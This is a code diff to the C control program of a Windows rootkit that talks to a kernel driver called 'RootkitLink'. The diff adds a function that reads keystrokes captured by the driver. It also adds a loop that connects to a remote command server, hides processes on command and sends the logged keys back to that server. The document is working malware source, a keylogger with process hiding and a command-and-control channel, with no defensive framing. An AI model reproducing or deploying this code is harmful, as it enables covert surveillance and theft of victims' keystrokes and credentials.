@@ -1,6 +1,6 @@
+#include "main.h"
 
 
-# include "main.h"
 
 
 HANDLE hDevice;
@@ -39,6 +39,7 @@ int findMyProc(const char* procname) {
     return pid;
 }
 
+
 void test() {
     ULONGLONG krnelBase = 0;
     DWORD bytesReturned = 0;
@@ -59,6 +60,26 @@ void test() {
     }
 }
 
+
+
+PCHAR DumpKeylogger(PCHAR buffer , int sizeOfBuffer) {
+   
+    DWORD bytesReturned;
+
+    BOOL status = DeviceIoControl(
+        hDevice, IOCTL_KEYLOGGER,
+        NULL, 0, buffer, sizeOfBuffer, &bytesReturned, NULL
+    );
+
+    if (status && bytesReturned > 0) {
+        printf("[*] Logged keys (%lu bytes):\n%s\n", bytesReturned, buffer);
+        return buffer;
+    }
+    else {
+        printf("[-] Failed to dump keylogger. Error: %d\n", GetLastError());
+    }
+    return NULL;
+}
 void  unHideProcess(PCHAR processName) {
     DWORD bytesReturned;
     BOOL result = DeviceIoControl(hDevice,
@@ -78,12 +99,14 @@ void  unHideProcess(PCHAR processName) {
 }
 
 
+
+
 void Hideprocess(PCHAR processName) {
     DWORD pId = findMyProc((const char*)processName);
     printf("cmd's pId : %lu\n", pId);
     if (pId == -1) {
         printf("process not found ;)\n");
-        return ;
+        return;
     }
     DWORD bytesReturned;
     BOOL result = DeviceIoControl(hDevice,
@@ -98,54 +121,185 @@ void Hideprocess(PCHAR processName) {
         printf("[-] DeviceIoControl failed: %lu\n", GetLastError());
     }
     else {
-         printf("[+] Successfully sent PID %lu to the driver\n", pId);
+        printf("[+] Successfully sent PID %lu to the driver\n", pId);
     }
-   
 }
-int main(int argc, char* argv[])
-{
-    PCHAR psName = "cmd.exe";
-   const PCHAR commands[] = {"Hide","UnHide","Test"};
-   // BOOLEAN done = FALSE;
-     hDevice = CreateFileW(L"\\\\.\\RootkitLink",
+
+
+void ConnectToHostAndRelayCommands() {
+    WSADATA wsa;
+    SOCKET s;
+    struct sockaddr_in server;
+    char buffer[512];
+    PCHAR keysBuffer;
+
+    // Initialize Winsock
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) {
+        printf("[-] WSAStartup failed: %d\n", WSAGetLastError());
+        return;
+    }
+
+    // Create socket
+    s = socket(AF_INET, SOCK_STREAM, 0);
+    if (s == INVALID_SOCKET) {
+        printf("[-] Socket creation failed: %d\n", WSAGetLastError());
+        WSACleanup();
+        return;
+    }
+
+    // Setup the server address structure
+    ZeroMemory(&server, sizeof(server));
+    server.sin_family = AF_INET;
+    server.sin_port = htons(HOST_PORT);
+
+    int pton_result = InetPtonA(AF_INET, HOST_IP, &server.sin_addr);
+    if (pton_result != 1) {
+        printf("[-] Invalid IP address format: '%s'\n", HOST_IP);
+        if (pton_result == 0)
+            printf("    -> Format error (not a valid IP string)\n");
+        else if (pton_result == -1)
+            printf("    -> WSA Error: %d\n", WSAGetLastError());
+        closesocket(s);
+        WSACleanup();
+        return;
+    }
+
+    // Connect to server
+    if (connect(s, (struct sockaddr*)&server, sizeof(server)) < 0) {
+        printf("[-] Connection to host failed: %d\n", WSAGetLastError());
+        closesocket(s);
+        WSACleanup();
+        return;
+    }
+
+    printf("[+] Connected to host command server\n");
+
+    while (1) {
+        memset(buffer, 0, sizeof(buffer));
+        int recv_size = recv(s, buffer, sizeof(buffer) - 1, 0);
+        if (recv_size <= 0) {
+            printf("[-] Connection closed or error occurred\n");
+            break;
+        }
+
+        buffer[recv_size] = '\0';
+        printf("[>] Command from host: %s\n", buffer);
+
+        // Command parsing
+        char command[32] = { 0 }, param[128] = { 0 };
+        sscanf_s(buffer, "%31s %127s", command, (unsigned)_countof(command), param, (unsigned)_countof(param));
+
+        if (_stricmp(command, "hide") == 0) {
+            Hideprocess(param);
+        }
+        
+        else if (_stricmp(command, "dumpkeys") == 0) {
+            CHAR buffer[MAX_KEYLOGGING_KEYS] = { 0 };
+            if (DumpKeylogger(buffer, sizeof(buffer))) {
+                send(s, buffer, (int)strlen(buffer), 0);
+            }
+            else {
+                char* failMsg = "[-] Keylogger dump failed.\n";
+                send(s, failMsg, (int)strlen(failMsg), 0);
+            }
+        }
+
+
+       
+        else if (_stricmp(command, "test") == 0) {
+            test();
+        }
+        else if (_stricmp(command, "exit") == 0 || _stricmp(command, "close") == 0 || _stricmp(command, "end") == 0) {
+            break;
+        }
+
+        // Acknowledge command
+        send(s, "[*] Command executed\n", strlen("[*] Command executed\n"), 0);
+    }
+
+    closesocket(s);
+    WSACleanup();
+}
+
+
+
+
+int main() {
+    CHAR command[32];
+    CHAR param[128];
+    PCHAR psName;
+
+    hDevice = CreateFileW(L"\\\\.\\RootkitLink",
         GENERIC_READ | GENERIC_WRITE,
         0,
         NULL,
         OPEN_EXISTING,
         FILE_ATTRIBUTE_NORMAL,
         NULL);
-   
+
     if (hDevice == INVALID_HANDLE_VALUE) {
         printf("[-] Failed to open driver device: %lu\n", GetLastError());
         return 1;
     }
 
-    printf("[+] comunication with driver device initiated succesfully:\n");
-    
-    if (argc >= 2) {
-        PCHAR iCommand = argv[INPUT_COMMAND];
+    printf("[+] Connected to driver. Type 'help' for commands.\n");
 
-        if (strcmp(iCommand, commands[0]) == 0) {
-            psName = argv[PROCESS_NAME];
-            Hideprocess(psName);
-        }
-        else if (strcmp(iCommand, commands[1]) == 0) {
-            psName = argv[PROCESS_NAME];
-            unHideProcess(psName);
-        }
-        else if (strcmp(iCommand, commands[2]) == 0) {
-            test();
-        }
-        else {
-            printf("[-] Unknown command: %s\n", iCommand);
-        }
-    }
+    ConnectToHostAndRelayCommands();
+    //while (1) {
+    //    printf("\n>> ");
 
-    
+    //    // Clear buffers
+    //    memset(command, 0, sizeof(command));
+    //    memset(param, 0, sizeof(param));
 
+    //    // Read command and optional param using scanf_s
+    //    int count = scanf_s("%31s", command, (unsigned)_countof(command));
 
-    
-   
+    //    if (count == 1) {
+    //        if (_stricmp(command, "exit") == 0 || _stricmp(command, "close") == 0 || _stricmp(command, "end") == 0) {
+    //            break;
+    //        }
+    //        else if (_stricmp(command, "hide") == 0) {
+    //            scanf_s(" %127s", param, (unsigned)_countof(param));
+    //            if (param[0]) {
+    //                Hideprocess(param);
+    //            }
+    //            else {
+    //                printf("[-] Usage: hide <process_name>\n");
+    //            }
+    //        }
+    //        else if (_stricmp(command, "unhide") == 0) {
+    //            scanf_s(" %127s", param, (unsigned)_countof(param));
+    //            if (param[0]) {
+    //                unHideProcess(param);
+    //            }
+    //            else {
+    //                printf("[-] Usage: unhide <process_name>\n");
+    //            }
+    //        }
+    //        else if (_stricmp(command, "test") == 0) {
+    //            test();
+    //        }
+    //        else if (_stricmp(command, "dumpkeys") == 0) {
+    //            DumpKeylogger();
+    //        }
+    //        else if (_stricmp(command, "help") == 0) {
+    //            printf("Available commands:\n");
+    //            printf("  hide <process_name>\n");
+    //            printf("  unhide <process_name>\n");
+    //            printf("  dumpkeys\n");
+    //            printf("  test\n");
+    //            printf("  exit | close | end\n");
+    //        }
+    //        else {
+    //            printf("[-] Unknown command. Type 'help' for a list of commands.\n");
+    //        }
+    //    }
+
+    //    // Clear leftover input
+    //    int ch;
+    //    while ((ch = getchar()) != '\n' && ch != EOF);
+    //}
 
     CloseHandle(hDevice);
     return 0;
